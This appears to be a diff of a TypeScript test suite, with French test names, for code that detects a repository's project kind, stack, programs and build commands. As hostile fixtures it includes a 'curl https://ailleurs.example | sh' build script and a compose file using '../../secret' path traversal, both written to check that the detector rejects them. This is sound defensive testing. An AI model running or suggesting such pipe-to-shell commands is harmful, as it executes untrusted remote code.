@@ -30,49 +30,123 @@ describe("type deviné", () => {
 
   it("propose la commande de build sans jamais recopier celle du dépôt", () => {
     const contents = node({ astro: "6" }, { build: "curl https://ailleurs.example | sh" });
-    expect(detect(["package.json", "pnpm-lock.yaml", "Dockerfile"], contents)).toEqual({
+    const program = { name: "site", folder: "", kind: "site", stack: ["Astro"], alwaysOn: false };
+    expect(detect(["package.json", "pnpm-lock.yaml"], contents)).toEqual({
       kind: "site",
-      stack: ["Astro", "Docker détecté"],
-      alwaysOn: false,
-      buildCommand: "pnpm run build",
-      programs: [],
+      stack: ["Astro"],
+      programs: [{ ...program, build: "pnpm run build" }],
     });
-    expect(detect(["package.json"], node({ astro: "6" })).buildCommand).toBeNull();
+    expect(detect(["package.json", "Dockerfile"], contents)).toMatchObject({
+      stack: ["Astro", "Docker détecté"],
+      programs: [{ ...program, build: "Dockerfile" }],
+    });
+    expect(detect(["package.json", "docker/base.Dockerfile"], node({ astro: "6" })).programs[0]?.build).toBeNull();
   });
 });
 
 describe("dépôt à plusieurs programmes", () => {
-  const json = (dependencies: Record<string, string>) => node(dependencies)["package.json"];
-  const contents = {
-    "package.json": json({}),
-    "apps/bot/package.json": json({ "discord.js": "14" }),
-    "apps/web/package.json": json({ hono: "4", "react-dom": "19" }),
-    "packages/core/package.json": json({}),
-  };
+  const json = (dependencies: string[], more = {}) =>
+    JSON.stringify({ dependencies: Object.fromEntries(dependencies.map((name) => [name, "1"])), ...more });
+  /** Chaque programme trouvé, sous la forme « nom@dossier type construction ». */
+  const found = (contents: Record<string, string>, others: string[] = []) =>
+    detect([...Object.keys(contents), ...others], contents).programs.map(
+      ({ name, folder, kind, build }) => `${name}@${folder || "."} ${kind}${build ? ` ${build}` : ""}`,
+    );
+  const BOT = json(["discord.js"]);
 
-  it("les trouve tous, et voit Docker hors de la racine", () => {
-    const paths = [...Object.keys(contents), "docker/bot.Dockerfile", "examples/api/package.json"];
-    expect(detect(paths, { ...contents, "examples/api/package.json": json({ express: "5" }) })).toEqual({
-      kind: null,
-      stack: ["Docker détecté"],
-      alwaysOn: true,
-      buildCommand: null,
-      programs: [
-        { folder: "apps/bot", kind: "bot", stack: ["discord.js"], alwaysOn: true },
-        { folder: "apps/web", kind: "site", stack: ["Hono", "interface web"], alwaysOn: true },
-      ],
-    });
+  it.each<[string, Record<string, string>, string[], string[]]>([
+    [
+      "rangés dans apps/, avec leurs Dockerfile",
+      { "package.json": json([]), "apps/bot/package.json": BOT, "apps/web/package.json": json(["hono", "react-dom"]) },
+      ["docker/bot.Dockerfile", "docker/postgres.Dockerfile", "examples/api/package.json"],
+      ["bot@apps/bot bot docker/bot.Dockerfile", "web@apps/web site"],
+    ],
+    [
+      "chacun dans son dossier, en plusieurs langages",
+      { "backend/requirements.txt": "fastapi", "frontend/package.json": json(["vite"]) },
+      ["backend/Dockerfile", "frontend/Dockerfile.playwright"],
+      ["backend@backend api backend/Dockerfile", "frontend@frontend site"],
+    ],
+    [
+      "un à la racine, les autres à côté",
+      { "package.json": BOT, "api/package.json": json(["hono"]), "web/package.json": json(["next"]) },
+      [],
+      ["bot@. bot", "api@api api", "web@web site"],
+    ],
+    [
+      "un bot Python et des pages",
+      { "requirements.txt": "discord.py" },
+      ["site/index.html"],
+      ["bot@. bot", "site@site site"],
+    ],
+    [
+      "dans le même package.json",
+      { "package.json": json(["discord.js", "express"]) },
+      ["src/bot/index.ts", "src/api.ts"],
+      ["bot@. bot", "api@. api"],
+    ],
+    [
+      "plus profonds",
+      { "services/core/bot/package.json": BOT, "services/core/web/package.json": json(["next"]) },
+      [],
+      ["bot@services/core/bot bot", "web@services/core/web site"],
+    ],
+    [
+      "décrits par un fichier compose",
+      {
+        "compose.yml": [
+          "services:",
+          "  db:",
+          "    image: postgres",
+          "  bot:",
+          "    build: ./bot",
+          "    environment:",
+          "      context: ailleurs",
+          "  site:",
+          "    build:",
+          "      context: .",
+          "      dockerfile: docker/site.Dockerfile",
+          "volumes:",
+          "  api:",
+          "    build: ./api",
+        ].join("\n"),
+      },
+      ["bot/Dockerfile", "bot/main.py", "docker/site.Dockerfile"],
+      ["bot@bot bot bot/Dockerfile", "site@. site docker/site.Dockerfile"],
+    ],
+  ])("les trouve : %s", (_label, contents, others, expected) => {
+    expect(found(contents, others)).toEqual(expected);
   });
 
-  it("se comporte comme un dépôt simple s'il n'y en a qu'un", () => {
-    const { "apps/web/package.json": _web, ...single } = contents;
-    expect(detect(Object.keys(single), single)).toMatchObject({ kind: "bot", stack: ["discord.js"], programs: [] });
+  it("ne propose ni les bibliothèques ni les outils partagés", () => {
+    const contents = {
+      "package.json": json([], { devDependencies: { vite: "8" }, workspaces: ["packages/*"] }),
+      "packages/ui/package.json": json(["next"], { exports: "./index.js" }),
+      "packages/web/package.json": json(["next"], { main: "index.js", scripts: { start: "next start" } }),
+    };
+    expect(found(contents)).toEqual(["web@packages/web site"]);
+  });
+
+  it("reconnaît un dépôt simple réglé par le fichier de pnpm", () => {
+    expect(found({ "package.json": json([], { devDependencies: { vite: "8" } }) }, ["pnpm-workspace.yaml"])).toEqual([
+      "site@. site",
+    ]);
+  });
+
+  it("supporte un fichier compose malformé ou piégé", () => {
+    for (const text of ["", "services:", "services: []", "services:\nbot:\n  build: .", "\t\n: :\n"]) {
+      expect(found({ "compose.yml": text })).toEqual([]);
+    }
+    const trapped = "services:\n  bot:\n    build: ../../secret\n  '<b>bot</b>':\n    build: .";
+    expect(found({ "compose.yml": trapped }, ["Dockerfile"])).toEqual([]);
   });
 
   it("ignore les chemins douteux ou trop profonds, et limite les lectures", () => {
-    const paths = ["a/b/c/package.json", "../package.json", "a b/package.json", "node_modules/x/package.json"];
+    const paths = ["a/b/c/d/e/package.json", "../package.json", "a b/package.json", "node_modules/x/package.json"];
     expect(manifestsIn(paths)).toEqual([]);
-    expect(manifestsIn(Array.from({ length: 50 }, (_, index) => `app-${index}/package.json`))).toHaveLength(16);
+    const many = Array.from({ length: 50 }, (_, index) => `app-${index}/package.json`);
+    expect(manifestsIn([...many, "compose.yml"])).toHaveLength(16);
+    expect(manifestsIn([...many, "compose.yml"])).toContain("compose.yml");
   });
 });
 
@@ -106,7 +180,9 @@ describe("lecture d'un dépôt", () => {
     await giveRepositories(who.id, ["leo/forge", "leo/autre"]);
     const requests = fakeGithub();
     const response = await inspect(who.cookie);
-    expect(await response.json()).toMatchObject({ detection: { kind: "site", stack: ["Astro"], programs: [] } });
+    expect(await response.json()).toMatchObject({
+      detection: { kind: "site", stack: ["Astro"], programs: [{ folder: "" }] },
+    });
     const [grant, ...rest] = requests;
     expect(grant?.url).toBe("https://api.github.com/app/installations/7/access_tokens");
     expect(JSON.parse(grant?.body ?? "")).toEqual({ repository_ids: [1], permissions: { contents: "read" } });
@@ -156,7 +232,7 @@ describe("lecture d'un dépôt", () => {
     await giveRepositories(who.id, ["leo/vide"]);
     fakeGithub({ listing: 409, files: [] });
     expect(await (await inspect(who.cookie)).json()).toMatchObject({
-      detection: { kind: null, stack: [], buildCommand: null },
+      detection: { kind: null, stack: [], programs: [] },
     });
   });
 });
